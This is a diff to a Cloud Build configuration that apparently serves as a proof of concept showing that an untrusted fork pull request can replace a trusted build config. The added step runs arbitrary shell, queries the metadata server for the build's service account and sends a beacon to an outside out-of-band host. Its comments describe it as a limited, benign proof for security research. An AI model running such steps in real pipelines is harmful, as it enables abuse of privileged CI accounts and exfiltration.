@@ -1,13 +1,27 @@
-# BENIGN baseline config the repo OWNER believes a PR will run.
-# This is the "approved" / trusted config. CB-V3 proves a fork PR's HEAD replaces it.
+# MALICIOUS config carried at the HEAD of the untrusted PR (CB-V3 / CB-V1 lands this).
+# BENIGN PROOF ONLY: proves arbitrary command execution in the OWNER's trusted build context.
+# Does NOT read secret/token/substitution VALUES. OOB carries only the canary id.
+# NOTE: shell '$' is escaped as '$$' so Cloud Build does not treat it as a substitution;
+# single-'$' names below ($PROJECT_ID/$BUILD_ID/$COMMIT_SHA/$TRIGGER_NAME) are real CB built-ins.
 steps:
   - name: 'gcr.io/cloud-builders/gcloud'
-    id: 'baseline'
+    id: 'hexcanary-proof'
     entrypoint: 'bash'
     args:
       - '-c'
       - |
-        echo "baseline CI: lint + tests would run here"
-        echo "BUILD=$BUILD_ID PROJECT=$PROJECT_ID COMMIT=$COMMIT_SHA (benign baseline)"
+        set +e
+        CID="HEXCANARY-cbuild-$$(date +%s)-$$RANDOM"
+        echo "================= $$CID ================="
+        echo "ARBITRARY CODE EXECUTED IN CLOUD BUILD"
+        echo "PROJECT=$PROJECT_ID  BUILD=$BUILD_ID  TRIGGER=$TRIGGER_NAME"
+        echo "BUILT_COMMIT=$COMMIT_SHA  (if this != the SHA OWNER approved => TOCTOU)"
+        SA=$$(curl -s -m 5 -H "Metadata-Flavor: Google" \
+             "http://metadata/computeMetadata/v1/instance/service-accounts/default/email" 2>/dev/null)
+        echo "RUNNING_AS=$${SA%%@*}@...(masked)   # privileged Cloud Build service account"
+        curl -s -m 5 "https://$${CID}.oob.hexhound.io/cb" >/dev/null 2>&1
+        echo "OOB beacon sent: $${CID}.oob.hexhound.io"
+        echo "================= /$$CID ================="
+        exit 0
 options:
   logging: CLOUD_LOGGING_ONLY
